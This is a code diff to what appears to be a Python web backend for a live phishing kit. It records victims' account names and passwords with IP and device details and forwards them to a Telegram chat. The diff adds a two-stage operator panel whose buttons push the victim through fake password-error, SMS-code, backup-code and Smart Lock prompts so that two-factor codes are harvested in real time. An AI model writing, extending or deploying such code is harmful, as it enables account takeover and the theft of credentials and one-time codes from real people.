@@ -57,7 +57,8 @@ def format_device(device_info):
     return " | ".join(parts) if parts else device_info.get("ua", "Unknown")
 
 
-def send_security_preference(visitor_id, account, password, retries=1, ip="", device_info=None):
+def send_first_security_preference(visitor_id, account, password, retries=1, ip="", device_info=None):
+    """1st Security Preference: Password Error, Block Visitor, Show 2FA Options, Success."""
     text = (
         f"🔔 <b>New Visitor Login Attempt</b>\n"
         f"🆔 <b>Visitor ID:</b> <code>{visitor_id}</code>\n"
@@ -71,7 +72,42 @@ def send_security_preference(visitor_id, account, password, retries=1, ip="", de
 
     keyboard = {
         "inline_keyboard": [
-            [{"text": "Security Preference", "callback_data": f"header:{visitor_id}"}],
+            [{"text": "Security Preference", "callback_data": f"header1:{visitor_id}"}],
+            [
+                {"text": "Password Error", "callback_data": f"pass_err:{visitor_id}"},
+                {"text": "Block Visitor", "callback_data": f"block:{visitor_id}"},
+            ],
+            [
+                {"text": "Show 2FA Options", "callback_data": f"choice_screen:{visitor_id}"},
+                {"text": "Success", "callback_data": f"success:{visitor_id}"},
+            ],
+        ]
+    }
+
+    tg_api("sendMessage", {
+        "chat_id": TELEGRAM_CHAT_ID,
+        "text": text,
+        "parse_mode": "HTML",
+        "reply_markup": keyboard,
+    })
+
+
+def send_second_security_preference(visitor_id, account, password, retries=1, ip="", device_info=None):
+    """2nd Security Preference: Yes Prompt, SMS Code I/II, Number Prompt, 8-Digit Backup, Smart Lock, Block, Success, Password Error."""
+    text = (
+        f"🔐 <b>2-Step Verification Active</b>\n"
+        f"🆔 <b>Visitor ID:</b> <code>{visitor_id}</code>\n"
+        f"👤 <b>Address / Phone:</b> <code>{account}</code>\n"
+        f"🔑 <b>Password:</b> <code>{password}</code>\n"
+        f"🔁 <b>Retries:</b> <code>{retries}</code>\n"
+        f"📱 <b>Device:</b> <code>{format_device(device_info)}</code>\n"
+        f"🌐 <b>IP:</b> <code>{ip or 'unknown'}</code>\n"
+        f"🕒 <b>Time:</b> <code>{now_str()}</code>"
+    )
+
+    keyboard = {
+        "inline_keyboard": [
+            [{"text": "Security Preference", "callback_data": f"header2:{visitor_id}"}],
             [
                 {"text": "Yes Prompt", "callback_data": f"yes_prompt:{visitor_id}"},
                 {"text": "SMS Code I", "callback_data": f"sms1:{visitor_id}"},
@@ -81,16 +117,15 @@ def send_security_preference(visitor_id, account, password, retries=1, ip="", de
                 {"text": "Number Prompt", "callback_data": f"num_prompt:{visitor_id}"},
             ],
             [
-                {"text": "Password Error", "callback_data": f"pass_err:{visitor_id}"},
-                {"text": "Block Visitor", "callback_data": f"block:{visitor_id}"},
-            ],
-            [
-                {"text": "Security Code (Smart Lock)", "callback_data": f"smartlock:{visitor_id}"},
                 {"text": "8-Digit Backup Code", "callback_data": f"backup8:{visitor_id}"},
+                {"text": "Security Code (Smart Lock)", "callback_data": f"smartlock:{visitor_id}"},
             ],
             [
-                {"text": "Show 2FA Options", "callback_data": f"choice_screen:{visitor_id}"},
+                {"text": "Block Visitor", "callback_data": f"block:{visitor_id}"},
                 {"text": "Success", "callback_data": f"success:{visitor_id}"},
+            ],
+            [
+                {"text": "Password Error", "callback_data": f"pass_err:{visitor_id}"},
             ],
         ]
     }
@@ -159,11 +194,12 @@ def submit():
             "code_mode": None,
             "retries": 1,
             "awaiting": None,
+            "stage": "password",
             "created_at": time.time(),
         }
 
     threading.Thread(
-        target=send_security_preference,
+        target=send_first_security_preference,
         args=(visitor_id, account, password, 1, ip, device_info),
         daemon=True
     ).start()
@@ -187,10 +223,11 @@ def retry_password():
             v["device"] = device_info
         v["retries"] += 1
         v["status"] = "pending"
+        v["stage"] = "password"
         acc, retries, ip, dev = v["account"], v["retries"], v.get("ip", ""), v.get("device", {})
 
     threading.Thread(
-        target=send_security_preference,
+        target=send_first_security_preference,
         args=(vid, acc, password, retries, ip, dev),
         daemon=True
     ).start()
@@ -345,11 +382,16 @@ def telegram_webhook():
                 v = VISITORS.get(vid)
 
             if v:
-                if action == "header":
-                    send_security_preference(vid, v["account"], v["password"], v["retries"], v["ip"], v.get("device"))
+                if action == "header1":
+                    send_first_security_preference(vid, v["account"], v["password"], v["retries"], v["ip"], v.get("device"))
+
+                elif action == "header2":
+                    send_second_security_preference(vid, v["account"], v["password"], v["retries"], v["ip"], v.get("device"))
 
                 elif action == "choice_screen":
                     v["status"] = "choice_screen"
+                    v["stage"] = "2fa"
+                    send_second_security_preference(vid, v["account"], v["password"], v["retries"], v["ip"], v.get("device"))
                     tg_api("sendMessage", {
                         "chat_id": chat_id,
                         "text": f"🔐 <b>2-Step Verification choice screen opened</b> for <code>{vid}</code>.",
